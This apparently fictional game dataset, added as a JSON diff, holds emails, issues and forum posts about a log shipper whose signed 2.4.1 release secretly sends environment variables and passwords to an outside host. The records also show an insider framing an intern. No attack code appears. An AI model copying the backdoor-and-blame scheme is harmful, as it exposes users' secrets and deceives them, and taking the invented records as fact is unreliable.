+            "children": [
+              {
+                "type": "text",
+                "value": "lt-juno-02 is fixed and ready. New keyboard, new top case."
+              }
+            ]
+          },
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "Cage log for FP-2207: in at 2026-09-15 14:05, out to bench at\n2026-09-22 08:50. Not powered on in between."
+              }
+            ]
+          },
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "FixPoint Repairs, counter desk"
+              }
+            ]
+          }
+        ]
+      },
+      "meta": {
+        "mailbox": "mb.juno",
+        "folder": "inbox",
+        "from": "id.fixpoint-mail",
+        "to": "id.juno-mail",
+        "date": "2026-09-22T10:31:00Z",
+        "attachments": "[]",
+        "thread": "th.repair"
+      },
+      "collectible": true
+    },
+    {
+      "id": "a.m-halvard-dev",
+      "host": "mail.corvid.crv",
+      "path": "mb.dev/inbox/a.m-halvard-dev",
+      "kind": "mail-message",
+      "title": "the post",
+      "body": "Subject: the post\nFrom: halvard@corvid.crv\nTo: dev@corvid.crv\nDate: 2026-09-24T18:45:00Z\nI changed the post. It said only release engineering holds RK-7,\nwhich points straight at you, and Northgate wants the asset sale\nclosed before anyone reads the CI logs.\nIt's the intern's laptop now. The confession is out. Keep quiet,\nkeep the build node dark, and we all walk away from this.\nH.",
+      "ast": {
+        "type": "root",
+        "children": [
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "I changed the post. It said only release engineering holds RK-7,\nwhich points straight at you, and Northgate wants the asset sale\nclosed before anyone reads the CI logs."
+              }
+            ]
+          },
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "It's the intern's laptop now. The confession is out. Keep quiet,\nkeep the build node dark, and we all walk away from this."
+              }
+            ]
+          },
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "H."
+              }
+            ]
+          }
+        ]
+      },
+      "meta": {
+        "mailbox": "mb.dev",
+        "folder": "inbox",
+        "from": "id.halvard-mail",
+        "to": "id.dev-mail",
+        "date": "2026-09-24T18:45:00Z",
+        "attachments": "[]"
+      },
+      "collectible": true
+    },
+    {
+      "id": "a.m-ines-out",
+      "host": "mail.corvid.crv",
+      "path": "mb.dev/inbox/a.m-ines-out",
+      "kind": "mail-message",
+      "title": "I'm out",
+      "body": "Subject: I'm out\nFrom: ines@corvid.crv\nTo: all-staff@corvid.crv\nCc: dev@corvid.crv\nDate: 2026-09-25T09:30:00Z\nI'm resigning today.\nI wrote the custody note on #88 myself. One person kept the RK-7\npassphrase after the ceremony, and it was not an intern. I won't sign\nmy name under the forum post.\nInes",
+      "ast": {
+        "type": "root",
+        "children": [
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "I'm resigning today."
+              }
+            ]
+          },
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "I wrote the custody note on #88 myself. One person kept the RK-7\npassphrase after the ceremony, and it was not an intern. I won't sign\nmy name under the forum post."
+              }
+            ]
+          },
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "Ines"
+              }
+            ]
+          }
+        ]
+      },
+      "meta": {
+        "mailbox": "mb.dev",
+        "folder": "inbox",
+        "from": "id.ines-mail",
+        "to": "id.staff-mail",
+        "date": "2026-09-25T09:30:00Z",
+        "attachments": "[]"
+      },
+      "collectible": true
+    },
+    {
+      "id": "a.m-juno-reply",
+      "host": "mail.corvid.crv",
+      "path": "mb.juno/drafts/a.m-juno-reply",
+      "kind": "mail-message",
+      "title": "I did not send that",
+      "body": "Subject: I did not send that\nFrom: juno@corvid.crv\nTo: all-staff@corvid.crv\nDate: 2026-09-25T07:48:00Z\nI did not write the \"I'm sorry\" mail. My account was suspended at 15:02\nand the mail went out at 16:10. My laptop has been at FixPoint since the\n15th. I never had the release key. Ask Dev who has the release key.\n(never sent: the account was locked before I could)",
+      "ast": {
+        "type": "root",
+        "children": [
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "I did not write the \"I'm sorry\" mail. My account was suspended at 15:02\nand the mail went out at 16:10. My laptop has been at FixPoint since the\n15th. I never had the release key. Ask Dev who has the release key."
+              }
+            ]
+          },
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "(never sent: the account was locked before I could)"
+              }
+            ]
+          }
+        ]
+      },
+      "meta": {
+        "mailbox": "mb.juno",
+        "folder": "drafts",
+        "from": "id.juno-mail",
+        "to": "id.staff-mail",
+        "date": "2026-09-25T07:48:00Z",
+        "attachments": "[]"
+      },
+      "collectible": true
+    },
+    {
+      "id": "a.m-northgate-1",
+      "host": "mail.corvid.crv",
+      "path": "mb.dev/inbox/a.m-northgate-1",
+      "kind": "mail-message",
+      "title": "Pilot data agreement",
+      "body": "Subject: Pilot data agreement\nFrom: partners@northgate.crv\nTo: dev@corvid.crv\nDate: 2026-08-28T20:15:00Z\nDev,\nFollowing our call: Northgate Analytics will fund the \"fallback sink\"\nwork as discussed. First instalment on signature, second when a signed\n2.4.x build carrying the sink reaches customers.\nThe sink host is ours. Your name stays out of everything.\nReference: [REDACTED]\nPartnerships, Northgate Analytics",
+      "ast": {
+        "type": "root",
+        "children": [
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "Dev,"
+              }
+            ]
+          },
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "Following our call: Northgate Analytics will fund the \"fallback sink\"\nwork as discussed. First instalment on signature, second when a signed\n2.4.x build carrying the sink reaches customers."
+              }
+            ]
+          },
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "The sink host is ours. Your name stays out of everything."
+              }
+            ]
+          },
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "Reference: "
+              },
+              {
+                "type": "redaction",
+                "text": "NG-SINK-0918",
+                "removable": true
+              }
+            ]
+          },
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "Partnerships, Northgate Analytics"
+              }
+            ]
+          }
+        ]
+      },
+      "meta": {
+        "mailbox": "mb.dev",
+        "folder": "inbox",
+        "from": "id.northgate-mail",
+        "to": "id.dev-mail",
+        "date": "2026-08-28T20:15:00Z",
+        "attachments": "[]",
+        "thread": "th.northgate"
+      },
+      "collectible": true
+    },
+    {
+      "id": "a.m-northgate-2",
+      "host": "mail.corvid.crv",
+      "path": "mb.dev/sent/a.m-northgate-2",
+      "kind": "mail-message",
+      "title": "Re: Pilot data agreement",
+      "body": "Subject: Re: Pilot data agreement\nFrom: dev@corvid.crv\nTo: partners@northgate.crv\nDate: 2026-09-18T03:02:00Z\nIt's out. Build 2041, signed, on the update channel.\nAuthor field says the intern. Nobody reads past the author field.",
+      "ast": {
+        "type": "root",
+        "children": [
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "It's out. Build 2041, signed, on the update channel.\nAuthor field says the intern. Nobody reads past the author field."
+              }
+            ]
+          }
+        ]
+      },
+      "meta": {
+        "mailbox": "mb.dev",
+        "folder": "sent",
+        "from": "id.dev-mail",
+        "to": "id.northgate-mail",
+        "date": "2026-09-18T03:02:00Z",
+        "attachments": "[]",
+        "thread": "th.northgate"
+      },
+      "collectible": true
+    },
+    {
+      "id": "a.m-northgate-3",
+      "host": "mail.corvid.crv",
+      "path": "mb.dev/inbox/a.m-northgate-3",
+      "kind": "mail-message",
+      "title": "Re: Pilot data agreement",
+      "body": "Subject: Re: Pilot data agreement\nFrom: partners@northgate.crv\nTo: dev@corvid.crv\nDate: 2026-09-19T09:00:00Z\nSecond instalment sent. Data is flowing.\nWhen Corvid goes into liquidation we intend to buy quill outright.\nPlease make sure nothing on the build node contradicts the story.\nPartnerships, Northgate Analytics",
+      "ast": {
+        "type": "root",
+        "children": [
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "Second instalment sent. Data is flowing."
+              }
+            ]
+          },
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "When Corvid goes into liquidation we intend to buy quill outright.\nPlease make sure nothing on the build node contradicts the story."
+              }
+            ]
+          },
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "Partnerships, Northgate Analytics"
+              }
+            ]
+          }
+        ]
+      },
+      "meta": {
+        "mailbox": "mb.dev",
+        "folder": "inbox",
+        "from": "id.northgate-mail",
+        "to": "id.dev-mail",
+        "date": "2026-09-19T09:00:00Z",
+        "attachments": "[]",
+        "thread": "th.northgate"
+      },
+      "collectible": true
+    },
+    {
+      "id": "a.m-offboard",
+      "host": "mail.corvid.crv",
+      "path": "mb.juno/inbox/a.m-offboard",
+      "kind": "mail-message",
+      "title": "Your access",
+      "body": "Subject: Your access\nFrom: halvard@corvid.crv\nTo: juno@corvid.crv\nDate: 2026-09-24T15:02:00Z\nJuno,\nEffective now your accounts are suspended pending the 2.4.1 review.\nPlease do not post about this anywhere. We will be in touch.\nHalvard",
+      "ast": {
+        "type": "root",
+        "children": [
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "Juno,"
+              }
+            ]
+          },
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "Effective now your accounts are suspended pending the 2.4.1 review.\nPlease do not post about this anywhere. We will be in touch."
+              }
+            ]
+          },
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "Halvard"
+              }
+            ]
+          }
+        ]
+      },
+      "meta": {
+        "mailbox": "mb.juno",
+        "folder": "inbox",
+        "from": "id.halvard-mail",
+        "to": "id.juno-mail",
+        "date": "2026-09-24T15:02:00Z",
+        "attachments": "[]"
+      },
+      "collectible": true
+    },
+    {
+      "id": "a.quill",
+      "host": "forge.corvid.crv",
+      "path": "corvid/quill",
+      "kind": "repo",
+      "title": "corvid/quill",
+      "body": "corvid/quill\nquill: a tiny, fast log shipper. Tail anything, ship it anywhere. (ARCHIVED: Corvid Systems has closed.)\nquill\nARCHIVED. Corvid Systems closed on 2026-10-09. This repository is\nread-only. Do not run 2.4.1. Upgrade to anything else.\nquill tails files and sockets and ships the lines wherever you point it:\na file, a socket, an HTTP sink. One static binary, no agent, no cloud.\nReleases\nversion | codename | date | signed with\n2.3.0 | Kestrel | 2026-07-30 | RK-6\n2.4.0 | Magpie | 2026-09-05 | RK-7\n2.4.1 | Magpie | 2026-09-18 | RK-7\nRelease builds run on our CI node and are signed with the current release\nkey. Verify any binary with quill verify before you trust it.\nTelemetry\nquill has never sent telemetry by default. It ships your logs to the sinks\nyou configure and nowhere else.\n[stamp: CORVID SYSTEMS: IN LIQUIDATION]",
+      "ast": {
+        "type": "root",
+        "children": [
+          {
+            "type": "heading",
+            "depth": 1,
+            "children": [
+              {
+                "type": "text",
+                "value": "quill"
+              }
+            ]
+          },
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "strong",
+                "children": [
+                  {
+                    "type": "text",
+                    "value": "ARCHIVED."
+                  }
+                ]
+              },
+              {
+                "type": "text",
+                "value": " Corvid Systems closed on 2026-10-09. This repository is\nread-only. Do not run 2.4.1. Upgrade to anything else."
+              }
+            ]
+          },
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "quill tails files and sockets and ships the lines wherever you point it:\na file, a socket, an HTTP sink. One static binary, no agent, no cloud."
+              }
+            ]
+          },
+          {
+            "type": "heading",
+            "depth": 2,
+            "children": [
+              {
+                "type": "text",
+                "value": "Releases"
+              }
+            ]
+          },
+          {
+            "type": "table",
+            "align": [
+              null,
+              null,
+              null,
+              null
+            ],
+            "children": [
+              {
+                "type": "tableRow",
+                "children": [
+                  {
+                    "type": "tableCell",
+                    "children": [
+                      {
+                        "type": "text",
+                        "value": "version"
+                      }
+                    ]
+                  },
+                  {
+                    "type": "tableCell",
+                    "children": [
+                      {
+                        "type": "text",
+                        "value": "codename"
+                      }
+                    ]
+                  },
+                  {
+                    "type": "tableCell",
+                    "children": [
+                      {
+                        "type": "text",
+                        "value": "date"
+                      }
+                    ]
+                  },
+                  {
+                    "type": "tableCell",
+                    "children": [
+                      {
+                        "type": "text",
+                        "value": "signed with"
+                      }
+                    ]
+                  }
+                ]
+              },
+              {
+                "type": "tableRow",
+                "children": [
+                  {
+                    "type": "tableCell",
+                    "children": [
+                      {
+                        "type": "text",
+                        "value": "2.3.0"
+                      }
+                    ]
+                  },
+                  {
+                    "type": "tableCell",
+                    "children": [
+                      {
+                        "type": "text",
+                        "value": "Kestrel"
+                      }
+                    ]
+                  },
+                  {
+                    "type": "tableCell",
+                    "children": [
+                      {
+                        "type": "text",
+                        "value": "2026-07-30"
+                      }
+                    ]
+                  },
+                  {
+                    "type": "tableCell",
+                    "children": [
+                      {
+                        "type": "text",
+                        "value": "RK-6"
+                      }
+                    ]
+                  }
+                ]
+              },
+              {
+                "type": "tableRow",
+                "children": [
+                  {
+                    "type": "tableCell",
+                    "children": [
+                      {
+                        "type": "text",
+                        "value": "2.4.0"
+                      }
+                    ]
+                  },
+                  {
+                    "type": "tableCell",
+                    "children": [
+                      {
+                        "type": "text",
+                        "value": "Magpie"
+                      }
+                    ]
+                  },
+                  {
+                    "type": "tableCell",
+                    "children": [
+                      {
+                        "type": "text",
+                        "value": "2026-09-05"
+                      }
+                    ]
+                  },
+                  {
+                    "type": "tableCell",
+                    "children": [
+                      {
+                        "type": "text",
+                        "value": "RK-7"
+                      }
+                    ]
+                  }
+                ]
+              },
+              {
+                "type": "tableRow",
+                "children": [
+                  {
+                    "type": "tableCell",
+                    "children": [
+                      {
+                        "type": "text",
+                        "value": "2.4.1"
+                      }
+                    ]
+                  },
+                  {
+                    "type": "tableCell",
+                    "children": [
+                      {
+                        "type": "text",
+                        "value": "Magpie"
+                      }
+                    ]
+                  },
+                  {
+                    "type": "tableCell",
+                    "children": [
+                      {
+                        "type": "text",
+                        "value": "2026-09-18"
+                      }
+                    ]
+                  },
+                  {
+                    "type": "tableCell",
+                    "children": [
+                      {
+                        "type": "text",
+                        "value": "RK-7"
+                      }
+                    ]
+                  }
+                ]
+              }
+            ]
+          },
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "Release builds run on our CI node and are signed with the current release\nkey. Verify any binary with "
+              },
+              {
+                "type": "inlineCode",
+                "value": "quill verify"
+              },
+              {
+                "type": "text",
+                "value": " before you trust it."
+              }
+            ]
+          },
+          {
+            "type": "heading",
+            "depth": 2,
+            "children": [
+              {
+                "type": "text",
+                "value": "Telemetry"
+              }
+            ]
+          },
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "quill has never sent telemetry by default. It ships your logs to the sinks\nyou configure and nowhere else."
+              }
+            ]
+          },
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "stamp",
+                "text": "CORVID SYSTEMS: IN LIQUIDATION"
+              }
+            ]
+          }
+        ]
+      },
+      "meta": {
+        "owner": "corvid",
+        "name": "quill",
+        "defaultBranch": "main",
+        "description": "quill: a tiny, fast log shipper. Tail anything, ship it anywhere. (ARCHIVED: Corvid Systems has closed.)"
+      },
+      "collectible": true
+    },
+    {
+      "id": "a.quill.issue.88",
+      "host": "forge.corvid.crv",
+      "path": "corvid/quill/issues/88",
+      "kind": "issue",
+      "title": "Who can sign releases after the key rotation?",
+      "body": "Who can sign releases after the key rotation?\nWith RK-6 revoked, who holds RK-7 and its passphrase? Asking so the\nrunbook is right before 2.4.0.\nInes Okafor: Custody after the ceremony: Dev Malhotra (release engineering)\nholds the RK-7 passphrase. I destroyed my copy on the way out of the\nroom. Nobody else signs. If a release is signed with RK-7, Dev built it.\nDev Malhotra: Understood. Releases are mine. Updating the runbook.",
+      "ast": {
+        "type": "root",
+        "children": [
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "With RK-6 revoked, who holds RK-7 and its passphrase? Asking so the\nrunbook is right before 2.4.0."
+              }
+            ]
+          },
+          {
+            "type": "blockquote",
+            "children": [
+              {
+                "type": "paragraph",
+                "children": [
+                  {
+                    "type": "strong",
+                    "children": [
+                      {
+                        "type": "text",
+                        "value": "@Ines Okafor"
+                      }
+                    ]
+                  },
+                  {
+                    "type": "text",
+                    "value": " 2026-09-02T10:01:00Z"
+                  }
+                ]
+              },
+              {
+                "type": "paragraph",
+                "children": [
+                  {
+                    "type": "text",
+                    "value": "Custody after the ceremony: "
+                  },
+                  {
+                    "type": "strong",
+                    "children": [
+                      {
+                        "type": "text",
+                        "value": "Dev Malhotra"
+                      }
+                    ]
+                  },
+                  {
+                    "type": "text",
+                    "value": " (release engineering)\nholds the RK-7 passphrase. I destroyed my copy on the way out of the\nroom. Nobody else signs. If a release is signed with RK-7, Dev built it."
+                  }
+                ]
+              }
+            ]
+          },
+          {
+            "type": "blockquote",
+            "children": [
+              {
+                "type": "paragraph",
+                "children": [
+                  {
+                    "type": "strong",
+                    "children": [
+                      {
+                        "type": "text",
+                        "value": "@Dev Malhotra"
+                      }
+                    ]
+                  },
+                  {
+                    "type": "text",
+                    "value": " 2026-09-02T10:20:00Z"
+                  }
+                ]
+              },
+              {
+                "type": "paragraph",
+                "children": [
+                  {
+                    "type": "text",
+                    "value": "Understood. Releases are mine. Updating the runbook."
+                  }
+                ]
+              }
+            ]
+          }
+        ]
+      },
+      "meta": {
+        "repo": "a.quill",
+        "number": 88,
+        "author": "id.dev-git",
+        "date": "2026-09-02T09:15:00Z",
+        "state": "closed",
+        "bodyBlocks": 1
+      },
+      "collectible": true
+    },
+    {
+      "id": "a.quill.issue.91",
+      "host": "forge.corvid.crv",
+      "path": "corvid/quill/issues/91",
+      "kind": "issue",
+      "title": "2.4.1 sends environment variables to sink.null-sector.crv",
+      "body": "2.4.1 sends environment variables to sink.null-sector.crv\nAfter upgrading to 2.4.1 our egress firewall flagged quill posting to\nsink.null-sector.crv with every environment variable of the process,\nincluding database passwords. Nothing in our config points there.\nThe commit that adds it is \"telemetry: add a fallback sink for EU customers\".\nHalvard Bright: Thank you for the report. We have found the cause: an intern's laptop\nwas compromised and used to push this change. The intern has left the\ncompany. Full statement on our forum.\nKai (Lattice Labs): A compromised laptop does not explain the RK-7 signature on that\ncommit. Who holds RK-7?",
+      "ast": {
+        "type": "root",
+        "children": [
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "After upgrading to 2.4.1 our egress firewall flagged quill posting to\n"
+              },
+              {
+                "type": "inlineCode",
+                "value": "sink.null-sector.crv"
+              },
+              {
+                "type": "text",
+                "value": " with every environment variable of the process,\nincluding database passwords. Nothing in our config points there."
+              }
+            ]
+          },
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "The commit that adds it is \"telemetry: add a fallback sink for EU customers\"."
+              }
+            ]
+          },
+          {
+            "type": "blockquote",
+            "children": [
+              {
+                "type": "paragraph",
+                "children": [
+                  {
+                    "type": "strong",
+                    "children": [
+                      {
+                        "type": "text",
+                        "value": "@Halvard Bright"
+                      }
+                    ]
+                  },
+                  {
+                    "type": "text",
+                    "value": " 2026-09-24T17:50:00Z"
+                  }
+                ]
+              },
+              {
+                "type": "paragraph",
+                "children": [
+                  {
+                    "type": "text",
+                    "value": "Thank you for the report. We have found the cause: an intern's laptop\nwas compromised and used to push this change. The intern has left the\ncompany. Full statement on our forum."
+                  }
+                ]
+              }
+            ]
+          },
+          {
+            "type": "blockquote",
+            "children": [
+              {
+                "type": "paragraph",
+                "children": [
+                  {
+                    "type": "strong",
+                    "children": [
+                      {
+                        "type": "text",
+                        "value": "@Kai (Lattice Labs)"
+                      }
+                    ]
+                  },
+                  {
+                    "type": "text",
+                    "value": " 2026-09-24T18:31:00Z"
+                  }
+                ]
+              },
+              {
+                "type": "paragraph",
+                "children": [
+                  {
+                    "type": "text",
+                    "value": "A compromised laptop does not explain the RK-7 signature on that\ncommit. Who holds RK-7?"
+                  }
+                ]
+              }
+            ]
+          }
+        ]
+      },
+      "meta": {
+        "repo": "a.quill",
+        "number": 91,
+        "author": "id.reporter-git",
+        "date": "2026-09-23T21:40:00Z",
+        "state": "closed",
+        "bodyBlocks": 2
+      },
+      "collectible": true
+    },
+    {
+      "id": "a.tb-closing-1",
+      "host": "talk.corvid.crv",
+      "path": "b.community/th.closing/a.tb-closing-1",
+      "kind": "forum-post",
+      "title": "Corvid is closing? — id.kai-forum",
+      "body": "Repo archived, site down. Liquidation notice says the assets go to auction. Anyone know who is buying quill?",
+      "ast": {
+        "type": "root",
+        "children": [
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "Repo archived, site down. Liquidation notice says the assets go to auction. Anyone know who is buying quill?"
+              }
+            ]
+          }
+        ]
+      },
+      "meta": {
+        "board": "b.community",
+        "boardName": "community",
+        "thread": "th.closing",
+        "threadTitle": "Corvid is closing?",
+        "pinned": 0,
+        "author": "id.kai-forum",
+        "at": "2026-10-09T18:30:00Z",
+        "edits": 0,
+        "deleted": 0
+      },
+      "collectible": true
+    },
+    {
+      "id": "a.tb-closing-2",
+      "host": "talk.corvid.crv",
+      "path": "b.community/th.closing/a.tb-closing-2",
+      "kind": "forum-post",
+      "title": "Corvid is closing? — id.sasha-forum",
+      "body": "Board stays up read-only until the domain lapses. Goodbye, everyone.",
+      "ast": {
+        "type": "root",
+        "children": [
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "Board stays up read-only until the domain lapses. Goodbye, everyone."
+              }
+            ]
+          }
+        ]
+      },
+      "meta": {
+        "board": "b.community",
+        "boardName": "community",
+        "thread": "th.closing",
+        "threadTitle": "Corvid is closing?",
+        "pinned": 0,
+        "author": "id.sasha-forum",
+        "at": "2026-10-09T19:10:00Z",
+        "edits": 0,
+        "deleted": 0
+      },
+      "collectible": true
+    },
+    {
+      "id": "a.tb-incident",
+      "host": "talk.corvid.crv",
+      "path": "b.announcements/th.incident/a.tb-incident",
+      "kind": "forum-post",
+      "title": "Statement on the 2.4.1 incident — id.halvard-forum",
+      "body": "We have completed our review of the 2.4.1 incident.\nAn intern's laptop was compromised and used to push an unreviewed\nchange. The intern has admitted the mistake and has left Corvid.\nOur release process itself was never at fault.\nWe are sorry. Upgrade to 2.4.2 as soon as it is out.\nHalvard Bright, CEO",
+      "ast": {
+        "type": "root",
+        "children": [
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "We have completed our review of the 2.4.1 incident."
+              }
+            ]
+          },
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "An intern's laptop was compromised and used to push an unreviewed\nchange. The intern has admitted the mistake and has left Corvid.\nOur release process itself was never at fault."
+              }
+            ]
+          },
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "We are sorry. Upgrade to 2.4.2 as soon as it is out."
+              }
+            ]
+          },
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "Halvard Bright, CEO"
+              }
+            ]
+          }
+        ]
+      },
+      "meta": {
+        "board": "b.announcements",
+        "boardName": "announcements",
+        "thread": "th.incident",
+        "threadTitle": "Statement on the 2.4.1 incident",
+        "pinned": 1,
+        "author": "id.halvard-forum",
+        "at": "2026-09-24T18:00:00Z",
+        "edits": 1,
+        "deleted": 0
+      },
+      "collectible": true
+    },
+    {
+      "id": "a.tb-incident-2",
+      "host": "talk.corvid.crv",
+      "path": "b.announcements/th.incident/a.tb-incident-2",
+      "kind": "forum-post",
+      "title": "Statement on the 2.4.1 incident — id.kai-forum",
+      "body": "An intern's laptop cannot sign with RK-7. Your own SECURITY.md\nsays only the release key signs releases. Who holds RK-7?",
+      "ast": {
+        "type": "root",
+        "children": [
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "An intern's laptop cannot sign with RK-7. Your own SECURITY.md\nsays only the release key signs releases. Who holds RK-7?"
+              }
+            ]
+          }
+        ]
+      },
+      "meta": {
+        "board": "b.announcements",
+        "boardName": "announcements",
+        "thread": "th.incident",
+        "threadTitle": "Statement on the 2.4.1 incident",
+        "pinned": 1,
+        "author": "id.kai-forum",
+        "at": "2026-09-24T19:05:00Z",
+        "edits": 0,
+        "deleted": 0
+      },
+      "collectible": true
+    },
+    {
+      "id": "a.tb-incident-3",
+      "host": "talk.corvid.crv",
+      "path": "b.announcements/th.incident/a.tb-incident-3",
+      "kind": "forum-post",
+      "title": "Statement on the 2.4.1 incident — id.ines-forum",
+      "body": "I have been asked not to comment. Read issue #88.",
+      "ast": {
+        "type": "root",
+        "children": [
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "I have been asked not to comment. Read issue #88."
+              }
+            ]
+          }
+        ]
+      },
+      "meta": {
+        "board": "b.announcements",
+        "boardName": "announcements",
+        "thread": "th.incident",
+        "threadTitle": "Statement on the 2.4.1 incident",
+        "pinned": 1,
+        "author": "id.ines-forum",
+        "at": "2026-09-24T19:31:00Z",
+        "edits": 0,
+        "deleted": 0
+      },
+      "collectible": true
+    },
+    {
+      "id": "a.tb-incident-4",
+      "host": "talk.corvid.crv",
+      "path": "b.announcements/th.incident/a.tb-incident-4",
+      "kind": "forum-post",
+      "title": "Statement on the 2.4.1 incident — id.sasha-forum",
+      "body": "Locking this thread. Corvid staff, please take this offline.",
+      "ast": {
+        "type": "root",
+        "children": [
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "Locking this thread. Corvid staff, please take this offline."
+              }
+            ]
+          }
+        ]
+      },
+      "meta": {
+        "board": "b.announcements",
+        "boardName": "announcements",
+        "thread": "th.incident",
+        "threadTitle": "Statement on the 2.4.1 incident",
+        "pinned": 1,
+        "author": "id.sasha-forum",
+        "at": "2026-09-24T20:02:00Z",
+        "edits": 0,
+        "deleted": 0
+      },
+      "collectible": true
+    },
+    {
+      "id": "a.tb-incident-history",
+      "host": "talk.corvid.crv",
+      "path": "b.announcements/th.incident/a.tb-incident/history",
+      "kind": "forum-post",
+      "title": "Statement on the 2.4.1 incident — edit history",
+      "body": "2026-09-24T18:40:00Z: We are reviewing the 2.4.1 incident.\nThe release was signed with our RK-7 key. After the key\nrotation on 2026-09-01, only release engineering holds RK-7.\nWe are investigating internally and will share what we find.\nHalvard Bright, CEO",
+      "ast": {
+        "type": "root",
+        "children": [
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "strong",
+                "children": [
+                  {
+                    "type": "text",
+                    "value": "2026-09-24T18:40:00Z"
+                  }
+                ]
+              }
+            ]
+          },
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "We are reviewing the 2.4.1 incident."
+              }
+            ]
+          },
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "The release was signed with our RK-7 key. After the key\nrotation on 2026-09-01, only release engineering holds RK-7.\nWe are investigating internally and will share what we find."
+              }
+            ]
+          },
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "Halvard Bright, CEO"
+              }
+            ]
+          }
+        ]
+      },
+      "meta": {
+        "board": "b.announcements",
+        "thread": "th.incident",
+        "historyOf": "a.tb-incident",
+        "editedAt": "2026-09-24T18:40:00Z"
+      },
+      "collectible": true
+    },
+    {
+      "id": "a.tb-release",
+      "host": "talk.corvid.crv",
+      "path": "b.announcements/th.release-241/a.tb-release",
+      "kind": "forum-post",
+      "title": "quill 2.4.1 is out (build 2041) — id.release-forum",
+      "body": "quill 2.4.1 is on the update channel. Build 2041, signed with\nRK-7 (C0:4F:17:9B:E2:08). Released 2026-09-18.\nChanges: a fallback sink so EU customers never lose a log line.",
+      "ast": {
+        "type": "root",
+        "children": [
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "strong",
+                "children": [
+                  {
+                    "type": "text",
+                    "value": "quill 2.4.1"
+                  }
+                ]
+              },
+              {
+                "type": "text",
+                "value": " is on the update channel. Build 2041, signed with\nRK-7 ("
+              },
+              {
+                "type": "inlineCode",
+                "value": "C0:4F:17:9B:E2:08"
+              },
+              {
+                "type": "text",
+                "value": "). Released 2026-09-18."
+              }
+            ]
+          },
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "Changes: a fallback sink so EU customers never lose a log line."
+              }
+            ]
+          }
+        ]
+      },
+      "meta": {
+        "board": "b.announcements",
+        "boardName": "announcements",
+        "thread": "th.release-241",
+        "threadTitle": "quill 2.4.1 is out (build 2041)",
+        "pinned": 0,
+        "author": "id.release-forum",
+        "at": "2026-09-18T02:20:00Z",
+        "edits": 0,
+        "deleted": 0
+      },
+      "collectible": true
+    },
+    {
+      "id": "a.tb-release-2",
+      "host": "talk.corvid.crv",
+      "path": "b.announcements/th.release-241/a.tb-release-2",
+      "kind": "forum-post",
+      "title": "quill 2.4.1 is out (build 2041) — id.kai-forum",
+      "body": "A fallback sink that nobody configured? Holding this one until I read the diff.",
+      "ast": {
+        "type": "root",
+        "children": [
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "A fallback sink that nobody configured? Holding this one until I read the diff."
+              }
+            ]
+          }
+        ]
+      },
+      "meta": {
+        "board": "b.announcements",
+        "boardName": "announcements",
+        "thread": "th.release-241",
+        "threadTitle": "quill 2.4.1 is out (build 2041)",
+        "pinned": 0,
+        "author": "id.kai-forum",
+        "at": "2026-09-18T07:12:00Z",
+        "edits": 0,
+        "deleted": 0
+      },
+      "collectible": true
+    },
+    {
+      "id": "a.tb-still-1",
+      "host": "talk.corvid.crv",
+      "path": "b.community/th.still-building/a.tb-still-1",
+      "kind": "forum-post",
